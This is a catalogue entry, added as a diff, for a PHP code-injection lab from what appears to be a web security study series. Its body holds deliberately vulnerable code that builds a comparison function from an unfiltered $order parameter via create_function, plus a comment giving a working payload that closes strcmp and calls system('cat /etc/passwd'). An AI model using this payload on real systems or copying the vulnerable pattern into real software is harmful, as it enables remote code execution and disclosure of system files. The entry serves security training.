@@ -1,0 +1,33 @@
+id: wsa/rce/code_exec_lab-02.php
+title: code_exec_lab-02.php
+category: Payloads
+tool: null
+vuln_class: Rce
+tags:
+- wsa
+- rce
+- php
+source_repo: Web-Security-Academy-Series
+source_path: rce/code_exec_lab-02.php
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/rce/code_exec_lab-02.php
+source_license: GPL-3.0-or-later
+upstream_hash: e014e354d5a026b568d1cb9d8a1b6a6ae610ce31ec5351a571de530771f97ac6
+ingest_hash: 6db1e323b9a8d7b6a8e5aa0fc4310d7353dffd178dbc9909dd9f01ff681e5967
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # code_exec_lab-02.php
+
+  ```php
+  <?php
+
+  //vuln code: no filtering on order, & can therfore inject and execute code in the order variable
+  // must close the strcmp() function without breaking it.
+  // exploit: /?order=name,1);}system('cat /etc/passwd');//
+  if (isset($order)) {
+    usort($users, create_function('$a, $b', 'return strcmp($a->'.$order.', $b->'.$order.');'));
+  }
+
+  ?>
+  ```
